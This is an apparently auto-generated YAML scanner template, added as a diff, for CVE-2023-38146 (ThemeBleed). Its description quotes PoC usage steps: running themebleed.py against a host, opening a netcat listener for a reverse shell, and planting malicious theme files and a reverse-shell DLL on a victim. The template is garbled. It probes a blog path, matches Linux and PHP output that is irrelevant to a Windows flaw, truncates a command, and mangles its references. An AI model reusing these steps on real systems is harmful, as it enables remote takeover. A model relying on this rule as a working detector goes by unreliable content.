@@ -1,0 +1,120 @@
+Id:
+VulnIde: 'vuln-Tss-5818'
+Name: 'CVE-2023-38146-Windows Themes 远程代码执行漏洞'
+CVEId: 'CVE-2023-38146'
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/posts/cve-2023-38146-poc/'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】CVE-2023-38146-Windows Themes 远程代码执行漏洞
+  
+  【复现要点（语料节选）】
+  %3Cp%3E#ThemeBleed BEP-2023-38146漏洞利用（Windows 11主题）%3C/p%3E
+  %3Cp%3E深受https://github.com/gabe-k/themebleed的启发，它仅在Windows上运行（这是我决定写这篇文章的原因）。%3C/p%3E
+  %3Cp%3E使用来自impack smbserver.py（https://github.com/fortra/impacket/blob/master/impacket/smbserver.py）的修改代码%3C/p%3E
+  %3Cp%3E有用的东西：https://github.com/TalAloni/SMBLibrary/blob/master/SMBLibrary/NTFileStore/Enums/NtCreateFile/ShareAccess.cs%3C/p%3E
+  %3Cp%3E博客文章：%3Cbr%3E
+  %3Ca href="https://jnns.de/posts/cve-2023-38146-poc/"%3Ehttps://jnns.de/posts/cve-2023-38146-poc/%3C/a%3E%3C/p%3E
+  %3Cp%3E##如何使用：%3C/p%3E
+  %3Cp%3E安装需求并运行应用程序：%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Epip3 install -r requirements.txt
+  python3 themebleed.py -r HOST -p 4711
+  # start nc listener in other shell
+  rlwrap -cAr nc -lvnp 4711
+  %3C/pre%3E
+  %3Cp%3E在易受攻击的机器上使用“evil_theme.theme”或“evil_theme.themepack”。%3C/p%3E
+  %3Cp%3E利润！%3C/p%3E
+  %3Ch2%3E自定义 DLL 文件 ：%3C/h2%3E
+  %3Cp%3E将带有输出函数“VerifyThemeVersion”的DLC放入%3Cbr%3E
+  "./ td/”名为“Aero. msstyles_vrf_evil. DLC”的文件夹。您应该能够通过使用Google或使用我的https://github.com/Jnnshschl/ThemeBleedReverseShellDLL.找到示例DLC%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Epip3 install -r requirements.txt
+  python3 themebleed.py -r HOST --no-dll
+  # start nc liste
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-10425）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=110425
+  https://github.com/Jnnshschl/CVE-2023-38146
+  https://github.com/gabe-k/themebleed的启发，它仅在Windows上运行（这是我决定写这篇文章的原因）。%3C/p%3E
+  https://github.com/fortra/impacket/blob/master/impacket/smbserver.py）的修改代码%3C/p%3E
+  https://github.com/TalAloni/SMBLibrary/blob/master/SMBLibrary/NTFileStore/Enums/NtCreateFile/ShareAccess.cs%3C/p%3E
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: CVE-2023-38146-Windows Themes 远程代码执行漏洞
+    Description: |
+      【语料描述】CVE-2023-38146-Windows Themes 远程代码执行漏洞
+      
+      【复现要点（语料节选）】
+      %3Cp%3E#ThemeBleed BEP-2023-38146漏洞利用（Windows 11主题）%3C/p%3E
+      %3Cp%3E深受https://github.com/gabe-k/themebleed的启发，它仅在Windows上运行（这是我决定写这篇文章的原因）。%3C/p%3E
+      %3Cp%3E使用来自impack smbserver.py（https://github.com/fortra/impacket/blob/master/impacket/smbserver.py）的修改代码%3C/p%3E
+      %3Cp%3E有用的东西：https://github.com/TalAloni/SMBLibrary/blob/master/SMBLibrary/NTFileStore/Enums/NtCreateFile/ShareAccess.cs%3C/p%3E
+      %3Cp%3E博客文章：%3Cbr%3E
+      %3Ca href="https://jnns.de/posts/cve-2023-38146-poc/"%3Ehttps://jnns.de/posts/cve-2023-38146-poc/%3C/a%3E%3C/p%3E
+      %3Cp%3E##如何使用：%3C/p%3E
+      %3Cp%3E安装需求并运行应用程序：%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Epip3 install -r requirements.txt
+      python3 themebleed.py -r HOST -p 4711
+      # start nc listener in other shell
+      rlwrap -cAr nc -lvnp 4711
+      %3C/pre%3E
+      %3Cp%3E在易受攻击的机器上使用“evil_theme.theme”或“evil_theme.themepack”。%3C/p%3E
+      %3Cp%3E利润！%3C/p%3E
+      %3Ch2%3E自定义 DLL 文件 ：%3C/h2%3E
+      %3Cp%3E将带有输出函数“VerifyThemeVersion”的DLC放入%3Cbr%3E
+      "./ td/”名为“Aero. msstyles_vrf_evil. DLC”的文件夹。您应该能够通过使用Google或使用我的https://github.com/Jnnshschl/ThemeBleedReverseShellDLL.找到示例DLC%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Epip3 install -r requirements.txt
+      python3 themebleed.py -r HOST --no-dll
+      # start nc liste
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-10425）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-10425)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-10425). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
